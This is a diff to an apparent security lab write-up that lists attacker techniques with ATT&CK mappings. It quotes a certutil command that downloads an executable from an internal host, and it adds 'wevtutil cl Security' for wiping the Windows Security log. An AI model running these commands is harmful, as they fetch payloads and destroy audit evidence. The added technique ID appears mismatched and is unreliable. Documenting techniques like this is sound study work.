@@ -171,3 +171,21 @@ certutil -urlcache -f http://10.0.17.24:8001/missing.exe C:\temp\file.exe
 certutil.exe is digitally signed by Microsoft, and is often used for legitimate purposes, meaning that it looks like legitimate traffic, even when an attacker is using it.
 
 **MITRE ATT&CK:** T1105 (Ingress Tool Transfer)
+
+***
+
+**Command:**
+
+wevtutil cl Security
+
+**Screenshot:**  
+<img width="365" height="37" alt="image" src="https://github.com/user-attachments/assets/4754dc42-5301-4092-a9df-b35734a0f978" />
+
+
+<img width="612" height="407" alt="image" src="https://github.com/user-attachments/assets/174499c5-c663-4978-b312-364e02fb7a21" />
+
+
+**Why this command evades detection:**
+This command deletes all events from the system's Security log. This evades detection by removing logs that could potentially alert the target of a cyber attack.
+
+**MITRE ATT&CK:** T1685.001 (Disable or Modify Tools: Disable or Modify Windows Event Log)
